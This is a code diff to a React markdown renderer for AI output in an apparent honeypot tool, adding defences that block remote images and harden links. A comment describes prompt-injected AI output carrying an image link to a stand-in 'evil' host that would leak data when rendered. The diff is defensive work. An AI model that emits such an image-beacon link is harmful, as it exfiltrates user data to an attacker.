@@ -22,6 +22,22 @@ export const CyberMarkdown: React.FC<CyberMarkdownProps> = ({ content, className
       <ReactMarkdown
         remarkPlugins={[remarkGfm]}
         components={{
+          // AI output can be steered by attacker text captured in the honeypot.
+          // Never auto-load remote images (a prompt-injected ![](https://evil/?leak=...)
+          // would beacon out on render); show the alt text instead.
+          img: ({ alt }) => (
+            <span className="text-slate-500 italic">[image: {alt || 'removed'}]</span>
+          ),
+          a: ({ href, children }) => (
+            <a
+              href={href}
+              target="_blank"
+              rel="noopener noreferrer nofollow"
+              className="text-[#00f0ff] underline underline-offset-2 hover:text-white"
+            >
+              {children}
+            </a>
+          ),
           h1: ({ children }) => (
             <h1 className="text-xl sm:text-2xl font-black text-white tracking-tight mt-6 mb-3 pb-2 border-b border-[#1e2638] flex items-center gap-2 text-[#00f0ff]">
               {children}
